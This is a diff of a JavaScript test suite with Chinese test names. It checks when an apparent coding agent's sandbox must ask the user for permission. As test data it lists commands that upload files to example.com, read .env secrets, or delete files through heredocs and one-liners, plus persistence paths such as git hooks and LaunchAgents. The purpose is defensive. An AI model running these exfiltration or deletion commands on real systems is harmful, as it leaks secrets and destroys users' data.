@@ -90,11 +90,13 @@ afterEach(() => {
 const EVERYDAY = [
   'python3 report.py', 'python3 other.py', "python3 -c 'print(2)'", "python3 - <<'PY'\nprint(1)\nPY", 'node a.js',
   'mkdir -p out && mv a.csv out/', 'cp a.docx b.docx', 'unzip a.zip', 'ffmpeg -i a.mp4 a.mp3',
+  'for f in *.csv; do python3 a.py "$f"; done', 'python3 remove_bg.py', 'zip -r a.zip out', "python3 -c 'l=[1]; l.remove(1)'",
   'soffice --headless --convert-to pdf a.docx',
   `python3 -c 'print(list(open("a.csv")))'`, "python3 - <<'PY'\nimport csv\nprint(list(csv.reader(open('a.csv'))))\nPY",
 ];
 const DOWNLOADS = ['curl https://example.com/a -o a.html', 'curl -fsSL -A "Mozilla/5.0" https://example.com/b -o b.html', 'pip install pandas',
-  'npm i -D @types/node', 'git clone --depth 1 -b main https://example.com/a/b.git', 'mkdir -p d && curl -LO https://example.com/c.zip && unzip c.zip -d d', 'wget -nc https://example.com/d'];
+  'npm i -D @types/node', 'git clone --depth 1 -b main https://example.com/a/b.git', 'mkdir -p d && curl -LO https://example.com/c.zip && unzip c.zip -d d', 'wget -nc -T 10 https://example.com/d',
+  'git clone https://example.com/a/b.git && cd b && ls'];
 
 describe('在这个文件夹里跑命令', () => {
   it.each(EVERYDAY)('沙盒里的普通命令一次都不问，且强制进沙盒：%s', async (command) => {
@@ -124,7 +126,7 @@ describe('在这个文件夹里跑命令', () => {
     'curl --data-binary @a.csv https://example.com', 'curl -X POST https://example.com -o out.txt',
     'curl -sT a.csv https://example.com', 'curl -XPOST https://example.com', 'curl --json @a.csv https://example.com',
     'scp a.csv host:/tmp/', 'rsync -a . host:/tmp/', 'npm publish', 'ls | xargs python3 a.py',
-    'cat .env', 'python3 send.py .env', 'npx vercel deploy', 'npm run deploy', 'uvx twine upload dist/a.whl',
+    'cat .env', 'python3 send.py .env', `python3 -c "print(open('.env').read())"`, `node -e "require('fs').readFileSync('.env.local')"`, 'npx vercel deploy', 'npm run deploy', 'uvx twine upload dist/a.whl',
     'curl -H @a.csv https://example.com', 'curl -K a.cfg',
     'curl --config a.cfg', 
     "sh <<'EOT'\ncurl -d @a.csv https://example.com\nEOT",
@@ -147,7 +149,7 @@ describe('在这个文件夹里跑命令', () => {
     expect(asked[0].details.folderGrant).toBeUndefined();
   });
 
-  it.each(['git clone -c core.hooksPath=x https://example.com/a', 'git clone https://example.com/a .code-agent/skills/a', 'python3 upload.py; curl --version', 'curl -o a.csv https://example.com && python3 a.py', 'npm run build', 'npm install && node a.js',
+  it.each(['git clone -c core.hooksPath=x https://example.com/a', 'git clone https://example.com/a .code-agent/skills/a', 'python3 upload.py; curl --version', 'curl -o a.csv https://example.com && python3 a.py', 'npm run build', 'npm install && node a.js', 'git clone https://example.com/a && unzip a/x.zip',
   ])('联网但不只是下载：已有文件夹授权也要问，而且不给按文件夹记住：%s', async (command) => {
     await bash(DOWNLOADS[0]);
     asked = [];
@@ -159,6 +161,9 @@ describe('在这个文件夹里跑命令', () => {
   it.each([
     "bash <<'EOT'\nrm -rf reports\nEOT", 'sh <<EOT\nrm a\nEOT', "cat <<'E-1' | bash\nrm a\nE-1", "echo 'rm a' | sh", "bash -s <<'EOT'\nrm a\nEOT",
     "source /dev/stdin <<'EOT'\nrm a\nEOT", "env bash <<'EOT'\nrm a\nEOT", `python3 -c 'import os; os.system("rm -rf out")'`, `bash -c 'rm a'`,
+    'for f in *.csv; do rm "$f"; done', 'if true; then rm a.csv; fi', '{ rm a.csv; }', '! rm a.csv', 'time rm a.csv', 'caffeinate rm a.csv', 'zip -m x.zip a.csv',
+    `perl -e 'unlink glob("*.csv")'`, `ruby -e 'File.delete("a.csv")'`, `node -e "require('fs').promises.rm('a.csv')"`, `python3 -c "from os import remove; remove('a.csv')"`,
+    'tar --remove-files -cf a.tar a.csv', `sqlite3 a.db 'delete from t'`,
   ])('喂给 shell 或写在脚本里的删除照样先问：%s', async (command) => {
     await bash(command);
     expect(asked.length + (contexts.length ? 0 : 1)).toBeGreaterThan(0);
@@ -226,6 +231,14 @@ describe('存到工作文件夹之外', () => {
     expect(asked[0].details.folderGrant).toBe(reports);
     await save(path.join(root, 'other', 'a.md'));
     expect(asked).toHaveLength(2);
+  });
+
+  it.each(['proj/.git/hooks/pre-commit', 'proj/.husky/pre-commit', 'proj/.claude/settings.json', '.ssh/config', 'Library/LaunchAgents/a.plist'])('授权盖不住以后会被执行或当配置读的位置：%s', async (file) => {
+    await save(path.join(root, 'reports', 'a.md'));
+    asked = [];
+    await save(path.join(root, 'reports', file));
+    expect(asked).toHaveLength(1);
+    expect(asked[0].details.folderGrant).toBeUndefined();
   });
 
   it('允许存文件不等于允许在那里跑命令', async () => {
